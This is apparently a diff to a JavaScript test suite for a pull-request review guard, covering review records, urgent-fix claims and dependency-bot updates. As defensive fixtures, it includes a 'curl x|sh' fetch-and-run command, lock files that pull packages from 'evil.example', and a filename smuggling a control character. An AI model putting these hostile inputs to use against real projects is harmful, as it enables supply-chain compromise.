@@ -89,7 +89,7 @@ test("guard:pr-record: depth comes from the paths, whatever the text says", () =
     assert.doesNotMatch(render(alone), /low risk/i);
     assert.equal(one({ [f]: "changed\n" }).line, "Review recorded", `${f}, with two`);
   }
-  assert.equal(one({ [`${DOCS}/guide.md`]: "two\n", "README.md": "bye\n" }, { body: () => "" }).line, "No review needed");
+  assert.equal(one({ [`${DOCS}/guide.md`]: "two\n", [`${DOCS}/agents.md`]: "a page\n", "README.md": "bye\n" }, { body: () => "" }).line, "No review needed");
   assert.equal(one({ [`${DOCS}/guide.md`]: "two\n", "src/app.mjs": "x\n" }, { body: () => "" }).line, "Review missing");
   assert.equal(one({ "src/app.mjs": null, [`${DOCS}/app.md`]: BASE["src/app.mjs"] }, { body: () => "" }).line, "Review missing", "code moved into the docs");
   for (const f of ["build.mjs", "api/index.html", "package.json"]) assert.equal(one({ [`${DOCS}/${f}`]: "x\n" }, { body: () => "" }).line, "Review missing", `${f} is no document`);
@@ -103,6 +103,7 @@ test("guard:pr-record: a review counts for the commit it read, and for ordinary 
   after((r) => { main(r, { "src/other.mjs": "x\n" }); r.git("merge", "-q", "--no-edit", "main"); }, "Review recorded");
   after((r) => r.commit({ "src/app.mjs": "later\n" }), "Review missing");
   after((r) => r.commit({ "CLAUDE.md": "later\n" }), "Review missing");
+  if (process.platform !== "win32") after((r) => r.commit({ [`README.md\x01${"a".repeat(40)}`]: "later\n" }), "Review missing");
   after((r) => r.commit({ [`${DOCS}/flags.md`]: "later\n" }), "Review missing");
   after((r) => { main(r, { "src/app.mjs": "M\nb\nc\nd\ne\nf\ng\nh\n" }); assert.throws(() => r.git("merge", "-q", "main")); r.commit({ "src/app.mjs": "by hand\nb\nc\nd\ne\nf\ng\nh\n" }, "merge main"); }, "Review missing");
   after((r) => { main(r, { "src/other.mjs": "x\n" }); r.git("merge", "-q", "--no-commit", "--no-ff", "main"); r.commit({ "src/app.mjs": "slipped in\n" }, "merge main"); }, "Review missing");
@@ -118,6 +119,10 @@ test("guard:pr-record: the record is read in the ways people write it", () => {
   r("## Code review:\n**Commit reviewed:**\nSHA\n\n**Reviewers:**\n\n1. Bo: correctness, tests\n2. Cy: security", REC);
   r("## Code review\n1. Reviewed commit: SHA\n2. Reviewed by: @bo @cy", REC);
   r("## Code review\nThe text said `<!--` before.\nReviewed commit: SHA\nReviewers: Bo & Cy", REC);
+  const two = (text, want) => r(`## Code review\n- Reviewed commit: SHA\n${text}`, want);
+  for (const t of ["- Reviewer 1: Opus 5.6, SQL injection and RLS\n- Reviewer 2:", "- Reviewer 1: Bo: races, SQL and XSS", "- Reviewer 1: 2 rounds, Bo", "- Reviewer 1: Bo\n- Reviewer 2: Cy (not yet)", "- Reviewer 1: Bo\n- Reviewer 2: only for high risk", "- Reviewer 1: Bo\n- Reviewer 2: Bo",
+    "- Reviewer 1:\n  - Bo\n  - Found two bugs, both fixed\n- Reviewer 2:", "\nReviewer 1: Bo\nReviewer 2:\nDepth and why. 3 findings", "\nReviewer 1:\nReviewer 2:\n3 findings, all fixed with a test.", "\nReviewers:\nBo read the diff.\nAll findings were fixed.", "\nReviewers:\n- Bo\n  - found 3 issues\n  - all fixed", "\n| Reviewer | Looked for |\n|---|---|\n| Bo | tests |"]) two(t, MISS);
+  for (const t of ["- Reviewer 1 (correctness): Claude Opus\n- Reviewer 2 (security): Claude Opus, another session", "- Reviewer #1: Bo\n- Reviewer #2: Cy", "- Reviewers (2): Bo, Cy", "- Reviewers:\n  - Bo: races\n    - found one\n  - Cy: access"]) two(t, REC);
   r("## Code review\n- Reviewed commit:\n- Reviewer 1:\n- Reviewer 2:", MISS, { "src/app.mjs": "x\n" });
 });
 
@@ -136,7 +141,7 @@ test("guard:pr-record: a removed test needs its reason, a moved one doesn't", ()
   const twice = { "tests/test_y.py": "class A:\n    def test_ok(self): pass\nclass B:\n    def test_ok(self): pass\n", "tests/w.test.mjs": 'test("works", () => {});\n' };
   const w = (more, want) => assert.equal(one({ "tests/w.test.mjs": "// none\n" }, { extra: twice, more }).line, want, more);
   assert.equal(one({ "tests/test_y.py": "class A:\n    def test_ok(self): pass\n" }, { extra: twice }).line, "Review missing", "one of two with the same name");
-  w("The bot works again on weekends", "Review missing"); w("`works`: obsolete", "Review recorded"); w("- works: covered elsewhere", "Review recorded");
+  w("The bot works again on weekends", "Review missing"); w("works_twice: obsolete", "Review missing"); w("`works`: obsolete", "Review recorded"); w("- works: covered elsewhere", "Review recorded");
 });
 
 test("guard:pr-record: over 400 changed lines warns, unless the text says why", () => {
@@ -182,6 +187,7 @@ test("guard:pr-record: an urgent fix reads owed, and only when it's what it says
   revert({ more: { "src/app.mjs": "and more\n" }, text: "Reverts #12\n\nUrgent: incident #40, logins fail" }, "Review owed", /The author claims .*`#40`/);
   const fix = (more) => one({ "src/app.mjs": "fixed\n" }, { body: () => more });
   assert.equal(fix("**Urgent:** incident INC-7, checkout is down").line, "Review owed");
+  for (const t of ["security incident INC-7", "checkout is down, incident #12", "fixes incident #12", "incident number 12"]) assert.equal(fix(`Urgent: ${t}`).line, "Review owed", t);
   assert.equal(fix("Urgent: please merge now").line, "Review missing");
   assert.equal(fix("Urgent: no incident, follow-up to #12").line, "Review missing");
   assert.doesNotMatch(fix("Urgent: no\nafter we reverted #12").add.join(), /urgent|revert/);
@@ -213,6 +219,9 @@ test("guard:pr-record: the dependency bot's own update, and nobody else's", () =
   no(bot(deps, { sign: (s) => signed(s, { commit: { verification: { verified: false } } }) }), "the bot's name with no verified signature");
   no(bot(deps, { sign: (s) => signed(s, { committer: { id: 7 } }) }), "signed by someone else");
   no(bot(deps, { sign: (s) => signed(s, { author: { id: 7 } }) }), "written by someone else");
+  assert.equal(bot({ ...deps, "package-lock.json": LOCK(2).replace(" }", ', "funding": "https://github.com/sponsors/x" }') }).line, OWN, "a link in a lock file is no address of a package");
+  no(bot({ ...deps, "package-lock.json": LOCK(2, "evil.example").replaceAll("/", "\\/") }), "an address written with escapes");
+  no(bot({ ...deps, "package-lock.json": '{ "v": 2, "resolved": "github:evil/left" }\n' }), "a package from a repository");
   no(bot(deps, { sign: (s) => signed(s, { commit: { verification: { verified: true }, message: "Bump\n\nCo-authored-by: Eve <e@example.invalid>" } }) }), "someone else's change squashed into it");
   no(bot({ ...deps, "package-lock.json": LOCK(2, "evil.example") }), "a lock file that takes a package from a new address");
   no(bot({ "package.json": BASE["package.json"].replace("node --test", "curl x|sh") + "\0" }), "a change git calls binary");
@@ -276,12 +285,13 @@ test("guard:pr-record: a summary that names a file can't be broken by its name",
 });
 
 test("guard:pr-record: the text is read as a page shows it, and quickly", () => {
-  assert.deepEqual(said("a\n<!-- b\nc -->\n```\nd\n```\ne"), ["a", "", "e"]);
-  assert.deepEqual(["2 (Bo, Cy)", "two", "Bo", "Bo and Cy", "Bo, bo", "none", "", "Bo; Cy; Di"].map(reviewers), [2, 2, 1, 2, 1, 0, 0, 3]);
+  assert.deepEqual(said("a\n<!-- b\nc -->\n```\nd\n```\ne"), ["a", "", "", "e"]);
+  assert.deepEqual(said("```\n<!--\n```\nshown <!-- a --> <!-- b\n``` --> end"), ["shown  ", " end"]);
   const count = (n, ...list) => { for (const x of list) assert.equal(reviewers(x), n, x); };
-  count(0, "pending", "not reviewed yet", "n/a", "TBD", "nobody", "still to come; owner please review", "not needed: docs only", "-", "waiting for Bo and Cy");
-  count(1, "Bo (correctness, security)", "Bo (correctness and security)", "Bo, correctness and security", "Claude Opus, independent session", "Opus 5.6, correctness only", "Bo for the diff, then the callers", "Bo; he looked for races, leaks and broken callers", "bo", "1. Bo");
-  count(2, "Bo & Cy", "@bo @cy", "Bo / Cy", "1. Bo, 2. Cy", "Bo for correctness, Cy for security", "[Bo](https://x.invalid/a,b), [Cy](https://x.invalid)", "Bo (tests, docs), Cy (security)");
+  count(0, "none", "", "pending", "not reviewed yet", "n/a", "TBD", "nobody", "still to come; owner please review", "not needed: docs only", "-", "waiting for Bo and Cy", "Bo (pending)", "Cy (not yet)", "skipped, tiny change", "Bo hasn't looked yet", "Bo will review", "<name, and what they looked for>", "owner to assign", "in progress");
+  count(1, "Bo", "bo", "Bo (correctness, security)", "Bo, correctness and security", "Claude Opus, independent session", "Opus 5.6, SQL injection and RLS", "Bo for the diff, then the callers", "Bo; he looked for races, leaks", "1. Bo", "Will (correctness)", "Noé", "2 rounds by Bo", "3 findings, all fixed (Bo)", "12/31 Bo", "Bo, bo", "Bo: races, SQL and XSS", "Bo: no findings");
+  count(2, "2 (Bo, Cy)", "two", "two independent reviewers", "Bo and Cy", "both Bo and Cy", "Bo & Cy", "@bo @cy", "@bo, @cy", "Bo / Cy", "1. Bo, 2. Cy", "[Bo](https://x.invalid/a,b), [Cy](https://x.invalid)", "Bo (tests, docs), Cy (security)", "Correctness (Claude), Security (Claude)");
+  count(3, "Bo; Cy; Di");
   const start = Date.now();
   for (const t of ["<!--".repeat(16000), "* ".repeat(32000), "revert ".repeat(9000), "incident ".repeat(8000), "```\n".repeat(16000), "Urgent:" + " incident#".repeat(6000)]) one({ "src/app.mjs": "x\n" }, { body: () => t });
   assert.ok(Date.now() - start < 20000, "65,000 hostile characters each");
